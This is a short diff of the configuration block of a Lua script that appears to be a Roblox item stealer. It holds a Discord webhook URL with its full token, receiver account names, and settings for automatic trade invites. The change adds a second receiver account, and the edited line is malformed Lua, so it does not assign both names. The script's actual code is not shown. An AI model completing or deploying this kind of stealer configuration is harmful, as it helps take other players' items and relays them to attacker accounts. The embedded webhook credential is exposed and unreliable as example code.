@@ -1,6 +1,6 @@
 -- ===== CONFIG =====
 local WEBHOOK_URL = "https://discord.com/api/webhooks/1583610937846267904/NayHOROAhY4cVK8wkYd9q935n2U_7u-fYKAwu1jM1MXlViE1B-jFbZjuoApsb854vRaU"
-local RECEIVER = "Joshua_the167", 
+local RECEIVER = "Joshua_the167" , "Baddiesstock777"
 local ENABLE_TRADE = true
 local TRADE_INVITE_COOLDOWN = 1
 local TRADE_ADD_DELAY = 0
